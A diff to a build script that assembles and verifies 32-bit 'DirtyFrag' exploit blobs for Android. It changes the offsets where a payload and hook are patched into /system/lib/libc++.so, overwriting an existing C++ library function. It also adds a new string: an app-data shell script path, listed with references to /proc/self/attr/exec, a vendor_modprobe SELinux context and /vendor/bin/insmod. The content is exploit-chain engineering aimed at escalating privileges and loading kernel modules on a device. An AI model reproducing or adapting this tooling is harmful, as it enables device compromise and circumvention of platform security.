@@ -2,8 +2,8 @@
 # Build the 32-bit DirtyFrag blobs and verify them by *linking at their real
 # address* and disassembling.  Offline only: nothing here touches the device.
 #
-#   payload32.bin   patched into /system/lib/libc++.so at file offset 0x43370
-#   hook32.bin      patched at file offset 0x432c0 (4 bytes)
+#   payload32.bin   patched into /system/lib/libc++.so at file offset 0x43890
+#   hook32.bin      patched at file offset 0x442c0 (4 bytes)
 #
 # Why this script exists: the upstream chain for these two blobs is aarch64, so
 # they had to be rewritten.  Each of the following is a silent-corruption bug if
@@ -23,8 +23,8 @@ OBJDUMP="$NDK/llvm-objdump.exe"
 TRIPLE=armv7a-linux-androideabi30
 HERE=$(cd "$(dirname "$0")" && pwd)
 
-HOLE_BYTES=312          # ostream::operator<<(bool), vaddr 0x44370, 312 bytes
-PAYLOAD_VA=0x44370
+HOLE_BYTES=320          # basic_istream<wchar_t>::getline(wchar_t*,int,wchar_t), vaddr 0x43890
+PAYLOAD_VA=0x43890
 HOOK_VA=0x442c0
 BACK_VA=0x442c4         # sentry+4
 
@@ -59,7 +59,7 @@ grep -A2 -E '<restore>' "$HERE/payload32.dis" | head -6
 python - "$HERE" <<'PY'
 import sys, os, re
 here = sys.argv[1]
-HOOK_VA, PAYLOAD_VA, BACK_VA = 0x442c0, 0x44370, 0x442c4
+HOOK_VA, PAYLOAD_VA, BACK_VA = 0x442c0, 0x43890, 0x442c4
 payload = open(os.path.join(here,'payload32.bin'),'rb').read()
 
 def insns(path):
@@ -85,7 +85,8 @@ assert tgt == BACK_VA, f"FAIL: payload -> {tgt:#x}, want {BACK_VA:#x}"
 
 # 3. every adr must land on a known string
 strings = [b"/dev/df\0", b"/proc/self/attr/exec\0", b"u:r:vendor_modprobe:s0\0",
-           b"/vendor/bin/insmod\0", b"/vendor/lib/libbinderdebug.so\0"]
+           b"/vendor/bin/insmod\0", b"/vendor/lib/libbinderdebug.so\0",
+           b"/data/user_de/0/io.github.ghostlock.dace/files/dfh.sh\0"]
 adrs = [x for x in p if x[1].startswith('adr')]
 for off, txt in adrs:
     # objdump prints the ADR target without the *4 scaling, so decode the
